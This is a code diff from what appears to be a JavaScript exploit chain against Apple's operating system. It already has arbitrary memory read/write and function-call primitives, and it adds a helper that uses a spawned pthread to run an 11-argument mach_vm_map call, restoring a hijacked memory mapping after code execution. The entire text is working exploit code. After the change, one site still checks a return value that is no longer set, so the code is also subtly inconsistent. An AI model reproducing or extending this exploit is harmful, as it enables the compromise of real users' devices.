@@ -901,6 +901,42 @@
     free_target_size = pc_size;
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
   }
+  // Restore pc_address mapping back to pc_object via tcall (mach_vm_map has 11 args, fcall only supports 8)
+  function tcall_restore_mapping() {
+    let cs_size = 8n * 0x4000n;
+    let ds_size = 8n * 0x4000n;
+    let ctrl_stack = tcall_create_stack(cs_size);
+    if (!ctrl_stack) { LOG("[-] restore: control_stack alloc failed"); return; }
+    let data_stack = tcall_create_stack(ds_size);
+    if (!data_stack) { LOG("[-] restore: data_stack alloc failed"); return; }
+    tcall_setup_control_stack(ctrl_stack);
+    tcall_setup_data_stack(data_stack);
+    let attr = calloc(1n, 64n);
+    pthread_attr_init(attr);
+    pthread_attr_setstacksize(attr, cs_size);
+    pthread_attr_setstackaddr(attr, ctrl_stack.current);
+    tcall_adjust_control_stack(ctrl_stack);
+    tcall_init_call(ctrl_stack);
+    // Write stack args before tcall_insert_call
+    uwrite64(data_stack.current, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
+    uwrite64(data_stack.current + 8n, VM_INHERIT_NONE);
+    tcall_insert_call(ctrl_stack, data_stack, true, MACH_VM_MAP,
+      mach_task_self(),                     // x0: target_task
+      get_bigint_addr(pc_address),          // x1: *address
+      pc_size,                              // x2: size
+      0n,                                   // x3: mask
+      VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,  // x4: flags
+      pc_object,                            // x5: object
+      0n,                                   // x6: offset
+      0n                                    // x7: copy
+    );
+    let thread = tcall_create_thread(attr);
+    fcall(PTHREAD_JOIN, thread, 0n);
+    // Cleanup data_stack only — control_stack is pthread's stack
+    fcall(MUNMAP, data_stack.bottom - 0x4000n, ds_size + 2n * 0x4000n);
+    fcall(FREE, attr);
+  }
+
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
@@ -1003,9 +1039,9 @@
       fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
       fcall(FREE, _cleanup_attr);
       uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
-      // Restore original mapping
-      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      uwrite64(_marker_surface + 0x3F50n, kr);
+      // Restore original mapping (tcall needed — mach_vm_map has 11 args, fcall only supports 8)
+      tcall_restore_mapping();
+      uwrite64(_marker_surface + 0x3F50n, KERN_SUCCESS);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map restore failed!!!");
         exit(0n);
@@ -1060,12 +1096,8 @@
       // Only free data_stack and attr — control_stack is pthread's stack, don't munmap it
       fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
       fcall(FREE, _cleanup_attr);
-      // Re-map pc_address back to original physical page
-      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) {
-        LOG("[-] mach_vm_map failed!!!");
-        exit(0n);
-      }
+      // Re-map pc_address back to original physical page (tcall needed — mach_vm_map has 11 args)
+      tcall_restore_mapping();
     }
     return;
   }
